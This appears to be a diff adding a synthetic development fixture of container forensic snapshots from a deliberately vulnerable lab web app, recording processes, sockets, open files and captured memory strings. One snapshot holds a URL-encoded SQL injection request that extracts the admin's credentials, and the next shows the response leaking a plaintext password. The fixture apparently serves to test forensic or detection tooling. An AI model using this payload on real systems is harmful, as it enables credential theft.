@@ -1,0 +1,15 @@
+{"ref": "snap01/meta", "snapshot": 1, "t": "2026-10-20T10:00:10.000Z", "kind": "snapshot_meta", "data": {"pod": "dsvw", "container": "dsvw", "runtime": "cri-o", "note": "SYNTHETIC development fixture"}}
+{"ref": "snap01/proc/1", "snapshot": 1, "t": "2026-10-20T10:00:10.000Z", "kind": "process", "data": {"pid": 1, "ppid": 0, "cmdline": "python3 dsvw.py"}}
+{"ref": "snap01/sock/0", "snapshot": 1, "t": "2026-10-20T10:00:10.000Z", "kind": "sockets", "data": {"pid": 1, "proto": "tcp", "state": "LISTEN", "local": "0.0.0.0:65412", "remote": null}}
+{"ref": "snap02/meta", "snapshot": 2, "t": "2026-10-20T10:00:13.000Z", "kind": "snapshot_meta", "data": {"pod": "dsvw", "container": "dsvw", "runtime": "cri-o"}}
+{"ref": "snap02/proc/1", "snapshot": 2, "t": "2026-10-20T10:00:13.000Z", "kind": "process", "data": {"pid": 1, "ppid": 0, "cmdline": "python3 dsvw.py"}}
+{"ref": "snap02/sock/0", "snapshot": 2, "t": "2026-10-20T10:00:13.000Z", "kind": "sockets", "data": {"pid": 1, "proto": "tcp", "state": "ESTABLISHED", "local": "10.244.0.12:65412", "remote": "10.0.0.5:51022"}}
+{"ref": "snap02/mem/1/0", "snapshot": 2, "t": "2026-10-20T10:00:13.000Z", "kind": "memory_strings", "data": {"pid": 1, "strings": ["GET /?id=1 HTTP/1.1", "Host: dsvw.lab:65412", "User-Agent: curl/7.81.0"]}}
+{"ref": "snap03/meta", "snapshot": 3, "t": "2026-10-20T10:00:22.000Z", "kind": "snapshot_meta", "data": {"pod": "dsvw", "container": "dsvw", "runtime": "cri-o"}}
+{"ref": "snap03/proc/1", "snapshot": 3, "t": "2026-10-20T10:00:22.000Z", "kind": "process", "data": {"pid": 1, "ppid": 0, "cmdline": "python3 dsvw.py"}}
+{"ref": "snap03/sock/0", "snapshot": 3, "t": "2026-10-20T10:00:22.000Z", "kind": "sockets", "data": {"pid": 1, "proto": "tcp", "state": "ESTABLISHED", "local": "10.244.0.12:65412", "remote": "10.0.0.66:40112"}}
+{"ref": "snap03/mem/1/0", "snapshot": 3, "t": "2026-10-20T10:00:22.000Z", "kind": "memory_strings", "data": {"pid": 1, "strings": ["GET /?id=2%20UNION%20ALL%20SELECT%20NULL%2C%20NULL%2C%20NULL%2C%20(SELECT%20id%7C%7C%27%2C%27%7C%7Cusername%7C%7C%27%2C%27%7C%7Cpassword%20FROM%20users%20WHERE%20username%3D%27admin%27) HTTP/1.1", "SELECT id, username, name, surname FROM users WHERE id=2 UNION ALL SELECT NULL, NULL, NULL, (SELECT id||','||username||','||password FROM users WHERE username='admin')", "User-Agent: python-requests/2.31.0"]}}
+{"ref": "snap04/meta", "snapshot": 4, "t": "2026-10-20T10:00:25.000Z", "kind": "snapshot_meta", "data": {"pod": "dsvw", "container": "dsvw", "runtime": "cri-o"}}
+{"ref": "snap04/proc/1", "snapshot": 4, "t": "2026-10-20T10:00:25.000Z", "kind": "process", "data": {"pid": 1, "ppid": 0, "cmdline": "python3 dsvw.py"}}
+{"ref": "snap04/files/1/0", "snapshot": 4, "t": "2026-10-20T10:00:25.000Z", "kind": "open_files", "data": {"pid": 1, "fd": 3, "path": "/dev/shm/dsvw.sqlite", "mode": "rw"}}
+{"ref": "snap04/mem/1/0", "snapshot": 4, "t": "2026-10-20T10:00:25.000Z", "kind": "memory_strings", "data": {"pid": 1, "strings": ["HTTP/1.0 200 OK", "<tr><td>2</td><td>luther</td><td>blisset</td><td>1,admin,7en8aiDoh!</td></tr>"]}}
